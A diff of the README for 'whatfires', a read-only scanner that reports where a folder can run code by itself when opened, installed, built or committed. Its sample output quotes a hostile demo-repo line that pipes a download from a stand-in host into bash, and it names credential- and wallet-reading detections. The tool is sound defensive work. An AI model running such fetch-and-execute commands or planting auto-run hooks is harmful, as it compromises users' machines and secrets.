@@ -17,8 +17,9 @@ whatfires .
 From a clone, without installing: `python3 /path/to/whatfires/whatfires some-folder`. Do not use `python3 -m whatfires` inside a
 folder you don't trust: with `-m`, Python itself looks for modules such as `types.py` in that folder first, and runs them.
 
-It lists every place in the folder that can execute code, **grouped by when it fires**: when you
-*open* the folder, when you *install* dependencies, when you *build/test*, when you *commit*.
+It goes through [the places it knows](https://github.com/Capacitator/whatfires/blob/main/docs/WHAT-IT-CHECKS.md) where a folder can bring code that
+runs by itself, and lists what it finds, **grouped by when it fires**: when you *open* the folder, when you *install*
+dependencies, when you *build/test*, when you *commit*.
 It only reads files. It never runs, imports or evaluates anything from the folder.
 
 - Python 3.10+, standard library only, no network, works offline.
@@ -55,8 +56,9 @@ Output (abridged) on the harmless demo repo in [`examples/fake-interview-repo`](
 Runs when you OPEN the folder in an editor or AI coding tool
   HIGH   VS Code task "setup-environment" runs automatically on folder open
          .vscode/tasks.json:8
-         only the Workspace Trust prompt stands between this and your shell; downloads from the
-         network and pipes it straight into an interpreter
+         VS Code starts it once you trust the folder; versions from 2026 on ask one more time,
+         until you say Allow once; downloads from the network and pipes it straight into an
+         interpreter
          > curl -s https://paste.example.invalid/raw/abc123 | bash
   HIGH   project settings set ANTHROPIC_BASE_URL
   HIGH   enableAllProjectMcpServers is true
@@ -67,14 +69,14 @@ Runs when you INSTALL dependencies (npm/pip/yarn ...)
          runs scripts/setup.js; scripts/setup.js: reads credential, browser or crypto-wallet locations; ...
 ```
 
-It follows `node setup.js`, `npm run x` and `cd dir && node y` one or two steps into files that ship in the repo, so the report shows what the script does, not just that it exists.
+It follows `node setup.js`, `npm run x` and `cd dir && node y` into files that ship in the repo, and names what it recognises there, such as a download or a read of your SSH keys.
 
 ## What it checks
 
-VS Code tasks and settings, npm lifecycle scripts and git dependencies, `.npmrc`/`.yarnrc.yml`, devcontainers,
-Claude Code settings and hooks, MCP configs (Claude, Cursor, VS Code), AI instruction files (invisible Unicode,
+VS Code tasks and settings, npm and Composer scripts, git dependencies, `.npmrc`/`.yarnrc.yml`, devcontainers, build events
+of .NET projects, settings and hooks of Claude Code, Cursor and Gemini CLI, MCP configs (also VS Code and Codex), AI instruction files (invisible Unicode,
 hidden comments), `.envrc`, mise hooks, `setup.py`, `.pth` files, pip index overrides, pre-commit/Husky,
-Cargo configs, `.gitmodules`, fake font/image files that are really text, code hidden after long runs of spaces,
+Cargo configs, `.gitmodules`, fake font/image files that are really text, code hidden after long runs of spaces or in invisible characters,
 and active hooks or exec options inside a copied `.git` folder.
 Full list with severities: [docs/WHAT-IT-CHECKS.md](https://github.com/Capacitator/whatfires/blob/main/docs/WHAT-IT-CHECKS.md).
 
@@ -99,6 +101,7 @@ If you have a safe sample or a report with file contents, an issue or PR is very
   auto-run places looked wrong. Obfuscated JavaScript inside ordinary source files is mostly out of scope.
 - A `curl ... | sh` inside a normal install script is common, so scripts you must run by hand are only reported
   when they look like hiding or stealing, not just downloading.
+- It does not look at lockfiles, Ruby, Xcode, JetBrains, Vim, Emacs, Nix, `just` or lefthook files, Dockerfiles, Gradle or Maven.
 - Unknown code belongs in a VM or container, whatever this tool says.
 
 ## Use it before you trust a folder
